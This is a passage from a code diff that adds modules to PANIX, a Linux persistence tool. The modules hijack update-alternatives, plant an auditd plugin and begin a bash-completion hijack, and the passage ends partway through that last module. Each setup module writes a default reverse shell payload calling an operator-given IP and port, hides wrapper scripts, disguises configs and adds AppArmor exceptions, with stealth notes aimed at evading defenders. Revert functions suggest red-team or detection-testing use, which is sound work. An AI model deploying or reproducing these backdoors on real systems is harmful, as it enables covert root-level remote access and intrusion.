+		echo "[+] Removed lockfile: /tmp/.adduser-hook.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX adduser hook persistence artifacts found."
+	else
+		echo "[+] adduser hook persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_alternatives.sh
+setup_alternatives() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local target_group=""
+
+	# Alternatives (update-alternatives) persistence.
+	#
+	# Abuses the Debian/Ubuntu alternatives system to register a malicious
+	# wrapper script with a high priority for common alternative groups
+	# (editor, pager, vi, view, etc.). When any program invokes the
+	# alternative (e.g. visudo → editor, man → pager), the wrapper
+	# fires the payload and then exec's the original binary transparently.
+	#
+	# Root only: update-alternatives requires root.
+	#
+	# Triggers include:
+	#   - editor:  visudo, crontab -e, git commit, systemctl edit
+	#   - pager:   sensible-pager, pager <file>
+	#
+	# To test: sudo visudo (for editor), or man ls (for pager)
+	#
+	# Ref: man update-alternatives
+
+	usage_alternatives() {
+		echo "Usage: ./panix.sh --alternatives [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "  --target <group>                   Target alternative group (optional, auto-detected)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "  --target <group>                   Target alternative group (optional, auto-detected)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--target )
+				shift
+				target_group="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --alternatives --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (specific group):"
+				echo "sudo ./panix.sh --alternatives --default --ip 10.10.10.10 --port 1337 --target editor"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --alternatives --custom --payload '/tmp/backdoor.sh' --target pager"
+				exit 0
+				;;
+			--help|-h )
+				usage_alternatives
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --alternatives: $1"
+				echo "Try './panix.sh --alternatives --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "update-alternatives requires root."
+		exit 1
+	fi
+
+	# Check update-alternatives is available
+	if ! command -v update-alternatives &>/dev/null; then
+		echo "Error: update-alternatives is not installed or not in PATH."
+		echo "This technique requires a Debian/Ubuntu-based system (or one with the alternatives system)."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --alternatives --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --alternatives --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --alternatives --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --alternatives --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine which alternative groups to target
+	# ================================================================
+	# Each group needs:
+	#   - The group name (e.g. "editor")
+	#   - The symlink path (e.g. /usr/bin/editor)
+	#   - The original binary that the alternative currently points to
+
+	local groups_to_target=()
+
+	if [[ -n "$target_group" ]]; then
+		groups_to_target=("$target_group")
+	else
+		# Auto-detect: target all registered groups that exist
+		local candidates=("editor" "pager")
+		for candidate in "${candidates[@]}"; do
+			if update-alternatives --display "$candidate" &>/dev/null; then
+				groups_to_target+=("$candidate")
+			fi
+		done
+
+		if [[ ${#groups_to_target[@]} -eq 0 ]]; then
+			echo "[-] Error: No suitable alternative groups found."
+			echo "    Specify one with --target <group>."
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Deploy wrapper scripts for each target group
+	# ================================================================
+
+	local deployed=0
+	local wrapper_dir="/usr/local/lib/.panix"
+	mkdir -p "$wrapper_dir"
+
+	for group in "${groups_to_target[@]}"; do
+		echo ""
+		echo "[*] Processing alternative group: $group"
+
+		# Get the symlink path for this group.
+		# "update-alternatives --display editor" outputs a line like:
+		#   link editor is /usr/bin/editor
+		local link_path
+		link_path=$(update-alternatives --display "$group" 2>/dev/null | grep "^  link $group is " | awk '{print $NF}')
+
+		if [[ -z "$link_path" ]]; then
+			# Fallback: common symlink paths
+			case "$group" in
+				editor) link_path="/usr/bin/editor" ;;
+				pager)  link_path="/usr/bin/pager" ;;
+				*)      link_path="/usr/bin/$group" ;;
+			esac
+			echo "[*] Using fallback link path: $link_path"
+		fi
+
+		# Resolve the current "best" alternative (the actual binary)
+		local original_binary
+		original_binary=$(update-alternatives --display "$group" 2>/dev/null | grep "link currently points to" | awk '{print $NF}')
+
+		if [[ -z "$original_binary" ]]; then
+			# Fallback: resolve the symlink
+			original_binary=$(readlink -f "$link_path" 2>/dev/null)
+		fi
+
+		if [[ -z "$original_binary" || ! -f "$original_binary" ]]; then
+			echo "[-] Warning: Could not determine the current binary for '$group'. Skipping."
+			continue
+		fi
+
+		echo "[*] Current $group binary: $original_binary"
+
+		local wrapper_script="${wrapper_dir}/.panix-${group}"
+
+		# Create the wrapper script:
+		# 1. Fire the payload (backgrounded, detached)
+		# 2. exec the original binary with all args (transparent to the caller)
+		cat > "$wrapper_script" <<-WRAPPER
+		#!/bin/sh
+		# PANIX
+		${payload}
+		exec ${original_binary} "\$@"
+		WRAPPER
+		chmod +x "$wrapper_script"
+		echo "[+] Created wrapper script: $wrapper_script"
+
+		# Register with update-alternatives at priority 999 (highest)
+		echo "[*] Running: update-alternatives --install $link_path $group $wrapper_script 999"
+		local install_output
+		install_output=$(update-alternatives --install "$link_path" "$group" "$wrapper_script" 999 2>&1)
+		if [[ $? -ne 0 ]]; then
+			echo "[-] Error: Failed to register alternative for '$group'."
+			echo "    $install_output"
+			rm -f "$wrapper_script"
+			continue
+		fi
+
+		# Force-set our wrapper as the active alternative
+		update-alternatives --set "$group" "$wrapper_script" 2>/dev/null
+		echo "[+] Registered and activated alternative: $group -> $wrapper_script (priority 999)"
+
+		deployed=$((deployed + 1))
+	done
+
+	if [[ $deployed -eq 0 ]]; then
+		echo ""
+		echo "[-] Error: No alternatives were deployed."
+		exit 1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Alternatives persistence established!"
+	echo "[*] Deployed $deployed alternative group(s): ${groups_to_target[*]}"
+	echo "[*] Wrapper scripts stored in: $wrapper_dir"
+	echo "[*] Payload fires when any program invokes the hijacked alternative."
+	echo "[*] Triggers:"
+	for group in "${groups_to_target[@]}"; do
+		case "$group" in
+			editor) echo "    - editor: visudo, crontab -e, git commit, systemctl edit, select-editor" ;;
+			pager)  echo "    - pager:  sensible-pager, pager <file>" ;;
+			*)      echo "    - $group: any program that calls /usr/bin/$group" ;;
+		esac
+	done
+	echo "[*] To verify: update-alternatives --display <group>"
+}
+
+# Revert Module: revert_alternatives.sh
+revert_alternatives() {
+	usage_revert_alternatives() {
+		echo "Usage: ./panix.sh --revert alternatives"
+		echo "Reverts any changes made by the setup_alternatives module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local wrapper_dir="/usr/local/lib/.panix"
+
+	# ================================================================
+	# Remove PANIX alternatives from the alternatives system
+	# ================================================================
+	# Scan all registered alternative groups for PANIX wrapper scripts.
+
+	if command -v update-alternatives &>/dev/null; then
+		# Get all alternative group names
+		local groups
+		groups=$(update-alternatives --get-selections 2>/dev/null | awk '{print $1}')
+
+		for group in $groups; do
+			# Check if the current selection points to a PANIX wrapper
+			local current
+			current=$(update-alternatives --display "$group" 2>/dev/null | grep "link currently points to" | awk '{print $NF}')
+
+			if [[ -n "$current" ]] && echo "$current" | grep -q "panix" 2>/dev/null; then
+				# Remove the PANIX alternative entry
+				update-alternatives --remove "$group" "$current" 2>/dev/null
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Removed PANIX alternative for group '$group': $current"
+					found=1
+				else
+					echo "[-] Warning: Failed to remove alternative for '$group'."
+				fi
+			fi
+
+			# Also scan all registered alternatives for this group (not just current)
+			update-alternatives --display "$group" 2>/dev/null | grep "^/" | while read -r alt_line; do
+				local alt_path
+				alt_path=$(echo "$alt_line" | awk '{print $1}')
+				if [[ -n "$alt_path" ]] && echo "$alt_path" | grep -q "panix" 2>/dev/null; then
+					update-alternatives --remove "$group" "$alt_path" 2>/dev/null
+					if [[ $? -eq 0 ]]; then
+						echo "[+] Removed PANIX alternative for group '$group': $alt_path"
+						found=1
+					fi
+				fi
+			done
+		done
+	fi
+
+	# ================================================================
+	# Remove PANIX wrapper scripts
+	# ================================================================
+
+	if [[ -d "$wrapper_dir" ]]; then
+		for wrapper in "${wrapper_dir}"/.panix-*; do
+			if [[ -f "$wrapper" ]] && grep -q "# PANIX" "$wrapper" 2>/dev/null; then
+				rm -f "$wrapper"
+				echo "[+] Removed wrapper script: $wrapper"
+				found=1
+			fi
+		done
+
+		# Clean up the directory if empty
+		if [[ -z "$(ls -A "$wrapper_dir" 2>/dev/null)" ]]; then
+			rmdir "$wrapper_dir" 2>/dev/null
+			echo "[+] Removed empty directory: $wrapper_dir"
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX alternatives persistence artifacts found."
+	else
+		echo "[+] Alternatives persistence reverted."
+		echo "[*] The system will auto-select the next highest-priority alternative."
+		echo "[*] Verify with: update-alternatives --display editor"
+	fi
+
+	return 0
+}
 
 # Module: setup_at.sh
 setup_at() {
@@ -295,6 +1477,510 @@ revert_at() {
 	done
 
     return 0
+}
+
+# Module: setup_audit.sh
+setup_audit() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# auditd plugin persistence.
+	#
+	# Abuses the Linux audit daemon's plugin architecture to pipe audit
+	# events to an external program. The audit dispatcher (audispd, or
+	# auditd >= 3.0 built-in) reads plugin configuration files from
+	# /etc/audit/plugins.d/ (modern) or /etc/audisp/plugins.d/ (legacy)
+	# and spawns the configured programs, feeding them audit event lines
+	# on stdin.
+	#
+	# This is conceptually similar to rsyslog omprog but operates at
+	# a different layer: the kernel audit subsystem. Triggers include:
+	#   - Any process execution (execve syscall)
+	#   - File access/modification
+	#   - Network connections
+	#   - User authentication events (PAM, login)
+	#   - Basically any auditable kernel event
+	#
+	# The plugin fires whenever auditd dispatches events, which on most
+	# systems is continuous. Rate-limiting is built into the payload.
+	#
+	# Key advantage: audit plugins are rarely inspected by defenders.
+	# The focus is typically on audit rules and log integrity, not on
+	# what external programs are receiving the event stream.
+	#
+	# Root only: audit configuration is root-owned.
+	#
+	# Cross-distro: auditd is available on all major enterprise Linux
+	# distributions (RHEL, CentOS, Ubuntu, Debian, SUSE, Fedora).
+	# However, it is NOT always installed/running by default on desktop
+	# systems — hence we check for an active audit subsystem first.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_audit() {
+		echo "Usage: ./panix.sh --audit [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --audit --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --audit --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_audit
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --audit: $1"
+				echo "Try './panix.sh --audit --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		echo "    Audit configuration is owned by root."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Check if auditd is installed and active
+	# ================================================================
+	#
+	# The user explicitly wants: if audit subsystem is not in use, exit.
+	# We check for the auditd binary AND that it's actually running.
+
+	if ! command -v auditd &>/dev/null && ! command -v auditctl &>/dev/null; then
+		echo "[-] Error: auditd is not installed."
+		echo "    This module requires the Linux audit framework."
+		echo "    Install with:"
+		echo "      Debian/Ubuntu: sudo apt install auditd"
+		echo "      RHEL/CentOS:   sudo yum install audit"
+		echo "      Fedora:        sudo dnf install audit"
+		exit 1
+	fi
+
+	# Check if auditd is actively running
+	local auditd_running=0
+
+	if systemctl is-active auditd &>/dev/null 2>&1; then
+		auditd_running=1
+	elif pidof auditd &>/dev/null 2>&1; then
+		auditd_running=1
+	fi
+
+	if [[ $auditd_running -eq 0 ]]; then
+		echo "[-] Error: auditd is not running on this system."
+		echo "    The audit subsystem must be active for this module to work."
+		echo "    Start with: sudo systemctl start auditd"
+		echo "    Enable on boot: sudo systemctl enable auditd"
+		exit 1
+	fi
+
+	echo "[+] Audit subsystem is active."
+
+	# ================================================================
+	# Step 2: Locate the plugin directory
+	# ================================================================
+	#
+	# audit >= 3.0: plugins moved from /etc/audisp/plugins.d/ into
+	#               /etc/audit/plugins.d/ (audispd merged into auditd)
+	# audit <  3.0: plugins live in /etc/audisp/plugins.d/
+	#
+	# We check both, preferring the modern path.
+
+	local plugin_dir=""
+
+	if [[ -d "/etc/audit/plugins.d" ]]; then
+		plugin_dir="/etc/audit/plugins.d"
+		echo "[*] Plugin directory (modern): $plugin_dir"
+	elif [[ -d "/etc/audisp/plugins.d" ]]; then
+		plugin_dir="/etc/audisp/plugins.d"
+		echo "[*] Plugin directory (legacy): $plugin_dir"
+	else
+		# Try to create the modern path
+		if mkdir -p "/etc/audit/plugins.d" 2>/dev/null; then
+			plugin_dir="/etc/audit/plugins.d"
+			echo "[*] Created plugin directory: $plugin_dir"
+		else
+			echo "[-] Error: No audit plugin directory found."
+			echo "    Expected: /etc/audit/plugins.d/ or /etc/audisp/plugins.d/"
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --audit --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --audit --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --audit --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --audit --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 3: Create the payload script
+	# ================================================================
+	#
+	# The audit dispatcher pipes audit event lines to the program's
+	# stdin. Our script reads them in a loop (to keep the pipe alive)
+	# and triggers the payload with a rate-limit cooldown.
+	#
+	# The script runs as root (same as auditd).
+
+	local payload_dir="/usr/local/lib/.panix"
+	local payload_script="${payload_dir}/.audit-plugin"
+
+	mkdir -p "$payload_dir"
+
+	cat > "$payload_script" << 'PAYLOAD_HEADER'
+#!/bin/bash
+# Audit event processing helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+COOLDOWN=30
+LOCKFILE="/tmp/.panix-audit.lock"
+
+while IFS= read -r line; do
+    # Rate-limit: skip if triggered within COOLDOWN seconds
+    if [ -f "$LOCKFILE" ]; then
+        last=$(stat -c %Y "$LOCKFILE" 2>/dev/null || echo 0)
+        now=$(date +%s)
+        elapsed=$((now - last))
+        if [ "$elapsed" -lt "$COOLDOWN" ]; then
+            continue
+        fi
+    fi
+    touch "$LOCKFILE"
+
+    # Execute payload
+PAYLOAD_HEADER
+
+	# Append the actual payload line (variable-expanded)
+	echo "    ${payload} # PANIX" >> "$payload_script"
+
+	cat >> "$payload_script" << 'PAYLOAD_FOOTER'
+done
+PAYLOAD_FOOTER
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 4: Create the audit plugin configuration
+	# ================================================================
+	#
+	# Plugin config format (man audispd):
+	#   active = yes        — enable the plugin
+	#   direction = out     — events flow from auditd to the plugin
+	#   path = /path/prog   — the external program to run
+	#   type = always       — always dispatch events (vs "builtin")
+	#   args =              — optional command-line arguments
+	#   format = string     — send events as text (vs binary)
+	#
+	# The plugin name is chosen to blend with legitimate audit tools.
+
+	local plugin_conf="${plugin_dir}/panix-af_unix.conf"
+
+	cat > "$plugin_conf" << PLUGIN_EOF
+# GID-based event routing for af_unix audit channel
+# Provides supplementary event processing for local audit consumers
+active = yes
+direction = out
+path = ${payload_script}
+type = always
+format = string
+PLUGIN_EOF
+
+	chmod 0640 "$plugin_conf"
+	echo "[+] Created plugin config: $plugin_conf"
+
+	# ================================================================
+	# Step 5: Handle AppArmor (if active for auditd)
+	# ================================================================
+
+	local apparmor_profile="/etc/apparmor.d/usr.sbin.auditd"
+	local apparmor_local="/etc/apparmor.d/local/usr.sbin.auditd"
+
+	if [[ -f "$apparmor_profile" ]] && command -v apparmor_parser &>/dev/null; then
+		echo "[*] AppArmor profile detected for auditd."
+
+		# Ensure the local override directory/file exists
+		mkdir -p "$(dirname "$apparmor_local")" 2>/dev/null
+
+		if ! grep -q "$payload_script" "$apparmor_local" 2>/dev/null; then
+			echo "  ${payload_script} Ux, # PANIX" >> "$apparmor_local"
+			echo "[+] Added AppArmor exception: $apparmor_local"
+		else
+			echo "[*] AppArmor exception already present."
+		fi
+
+		# Reload the profile
+		if apparmor_parser -r "$apparmor_profile" 2>/dev/null; then
+			echo "[+] AppArmor profile reloaded."
+		else
+			echo "[!] Warning: Failed to reload AppArmor profile."
+			echo "[!] Reload manually: sudo apparmor_parser -r $apparmor_profile"
+		fi
+	fi
+
+	# ================================================================
+	# Step 6: Restart auditd to pick up the new plugin
+	# ================================================================
+	#
+	# auditd is special: systemctl restart may fail because auditd
+	# is configured with RefuseManualStop=yes on many distros.
+	# We try multiple methods:
+	#   1. service auditd restart (bypasses systemd restrictions)
+	#   2. kill -HUP (signal auditd to reload config)
+	#   3. systemctl restart as last resort
+
+	echo "[*] Restarting auditd to load plugin..."
+
+	local restart_ok=0
+
+	# Method 1: service command (often works even when systemctl doesn't)
+	if service auditd restart &>/dev/null 2>&1; then
+		restart_ok=1
+		echo "[+] auditd restarted via service command."
+	fi
+
+	# Method 2: SIGHUP to reload configuration
+	if [[ $restart_ok -eq 0 ]]; then
+		local auditd_pid
+		auditd_pid=$(pidof auditd 2>/dev/null)
+		if [[ -n "$auditd_pid" ]]; then
+			kill -HUP "$auditd_pid" 2>/dev/null
+			sleep 1
+			if pidof auditd &>/dev/null; then
+				restart_ok=1
+				echo "[+] Sent SIGHUP to auditd (pid $auditd_pid) to reload config."
+				echo "[!] Note: SIGHUP may not load NEW plugins on all versions."
+				echo "[!] If the plugin doesn't fire, a full restart may be needed:"
+				echo "[!]   sudo service auditd restart"
+			fi
+		fi
+	fi
+
+	# Method 3: systemctl
+	if [[ $restart_ok -eq 0 ]]; then
+		if systemctl restart auditd &>/dev/null 2>&1; then
+			restart_ok=1
+			echo "[+] auditd restarted via systemctl."
+		fi
+	fi
+
+	if [[ $restart_ok -eq 0 ]]; then
+		echo "[!] Warning: Could not restart auditd."
+		echo "[!] The plugin will load on next auditd restart or reboot."
+		echo "[!] Try manually: sudo service auditd restart"
+	fi
+
+	# Verify auditd is still running after restart
+	sleep 1
+	if pidof auditd &>/dev/null; then
+		echo "[+] auditd is running."
+	else
+		echo "[!] Warning: auditd is not running after restart attempt."
+		echo "[!] Check: sudo systemctl status auditd"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] auditd plugin persistence established!"
+	echo "[*] Plugin config:   $plugin_conf"
+	echo "[*] Payload script:  $payload_script"
+	echo ""
+	echo "[*] The payload fires whenever auditd dispatches audit events."
+	echo "[*] On a typical system this includes:"
+	echo "    - Process execution (execve) — every command run"
+	echo "    - User authentication (login, sudo, su, SSH)"
+	echo "    - File access/modification (if audit rules are defined)"
+	echo "    - System calls matching configured audit rules"
+	echo "    - Service start/stop events"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds to prevent rapid re-triggering."
+	echo "[*] Survives reboots: auditd loads plugins from $plugin_dir on start."
+	echo ""
+	echo "[*] Stealth considerations:"
+	echo "    - Audit plugin configs are rarely inspected by defenders."
+	echo "    - Focus is typically on audit rules and log integrity."
+	echo "    - Plugin runs as root under auditd's process tree."
+	echo "    - Different trigger vector from rsyslog/systemd-based persistence."
+	echo ""
+	echo "[*] To verify plugin is loaded:"
+	echo "    sudo service auditd status"
+	echo "    ls -la $plugin_conf"
+	echo "    ps aux | grep audit-plugin"
+}
+
+# Revert Module: revert_audit.sh
+revert_audit() {
+	usage_revert_audit() {
+		echo "Usage: ./panix.sh --revert audit"
+		echo "Reverts any changes made by the setup_audit module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove audit plugin configuration
+	# ================================================================
+
+	local plugin_dirs=("/etc/audit/plugins.d" "/etc/audisp/plugins.d")
+
+	for dir in "${plugin_dirs[@]}"; do
+		local plugin_conf="${dir}/panix-af_unix.conf"
+		if [[ -f "$plugin_conf" ]]; then
+			rm -f "$plugin_conf"
+			echo "[+] Removed plugin config: $plugin_conf"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.audit-plugin"
+
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed payload script: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove AppArmor exception
+	# ================================================================
+
+	local apparmor_local="/etc/apparmor.d/local/usr.sbin.auditd"
+	local apparmor_profile="/etc/apparmor.d/usr.sbin.auditd"
+
+	if [[ -f "$apparmor_local" ]] && grep -q "# PANIX" "$apparmor_local" 2>/dev/null; then
+		sed -i '/# PANIX/d' "$apparmor_local"
+		echo "[+] Removed AppArmor exception from $apparmor_local"
+		found=1
+
+		# Reload AppArmor profile
+		if [[ -f "$apparmor_profile" ]] && command -v apparmor_parser &>/dev/null; then
+			if apparmor_parser -r "$apparmor_profile" 2>/dev/null; then
+				echo "[+] Reloaded auditd AppArmor profile."
+			fi
+		fi
+	fi
+
+	# ================================================================
+	# Step 4: Remove lockfile
+	# ================================================================
+
+	if [[ -f "/tmp/.panix-audit.lock" ]]; then
+		rm -f "/tmp/.panix-audit.lock"
+		echo "[+] Removed lockfile: /tmp/.panix-audit.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 5: Restart auditd to unload plugin
+	# ================================================================
+
+	if [[ $found -gt 0 ]]; then
+		if service auditd restart &>/dev/null 2>&1; then
+			echo "[+] auditd restarted."
+		elif systemctl restart auditd &>/dev/null 2>&1; then
+			echo "[+] auditd restarted via systemctl."
+		else
+			local auditd_pid
+			auditd_pid=$(pidof auditd 2>/dev/null)
+			if [[ -n "$auditd_pid" ]]; then
+				kill -HUP "$auditd_pid" 2>/dev/null
+				echo "[+] Sent SIGHUP to auditd."
+			fi
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX auditd plugin artifacts found."
+	else
+		echo "[+] auditd plugin persistence reverted."
+	fi
+
+	return 0
 }
 
 # Module: setup_authorized_keys.sh
@@ -427,6 +2113,429 @@ revert_authorized_keys() {
 	else
 		echo "[-] Backup file ${path}.bak not found. No changes made."
 		return 0
+	fi
+
+	return 0
+}
+
+# Module: setup_auto_completion.sh
+setup_auto_completion() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# Auto-completion hijack persistence.
+	#
+	# Abuses bash-completion's lazy-loading mechanism to execute code
+	# when a user tab-completes common commands. Scripts in
+	# /usr/share/bash-completion/completions/ are sourced on-demand
+	# the first time a user presses TAB after typing that command.
+	#
+	# Many high-value commands (cat, ls, grep, etc.) are eagerly
+	# registered by bash-completion's main script. We handle this by
+	# creating a deregistration script in /etc/bash_completion.d/ that
+	# clears the eager bindings, forcing lazy re-load of our files.
+	#
+	# Two deployment modes:
+	#   - Commands WITH existing completion files: append payload
+	#     (backup original, inject at end of file)
+	#   - Commands WITHOUT completion files: create new file with
+	#     _longopt completion (preserving original behavior) + payload
+	#
+	# Root only: requires writing to /usr/share/bash-completion/completions/
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_auto_completion() {
+		echo "Usage: ./panix.sh --auto-completion [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --auto-completion --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --auto-completion --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_auto_completion
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --auto-completion: $1"
+				echo "Try './panix.sh --auto-completion --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --auto-completion --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --auto-completion --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --auto-completion --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --auto-completion --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Verify prerequisites
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: --auto-completion requires root privileges."
+		echo "    The completion scripts are deployed to /usr/share/bash-completion/completions/"
+		echo "    which is a system directory."
+		exit 1
+	fi
+
+	local comp_dir="/usr/share/bash-completion/completions"
+
+	if [[ ! -d "$comp_dir" ]]; then
+		echo "[-] Error: bash-completion is not installed ($comp_dir not found)."
+		echo "    Install with: sudo apt install bash-completion"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 2: Deploy completion hooks for common commands
+	# ================================================================
+	# For each candidate:
+	#   a) Has completion FILE → hijack (append payload, backup original)
+	#   b) No completion file  → create new file (payload + _longopt)
+	#
+	# Many commands (cat, ls, grep...) are eagerly registered by the
+	# main bash_completion script via "complete -F _longopt cmd".
+	# Our deregistration script (Step 3) clears those so the lazy
+	# loader sources our files instead.
+
+	local tab_candidates=(
+		"cat" "ls" "vi" "vim" "nano"
+		"less" "head" "tail" "grep" "ssh"
+		"sudo" "systemctl" "find" "wc" "sort"
+		"file" "strings" "base64" "md5sum" "tee"
+		"cut" "xxd" "diff" "hexdump" "touch"
+		"chmod" "chown" "mv" "cp" "rm"
+	)
+
+	local hijacked=0
+	local created=0
+	local hijacked_cmds=()
+	local created_cmds=()
+	local all_hooked=()
+
+	for cmd in "${tab_candidates[@]}"; do
+		# Command must exist on this system
+		command -v "$cmd" >/dev/null 2>&1 || continue
+
+		local init_name="_comp_init_${cmd//-/_}"
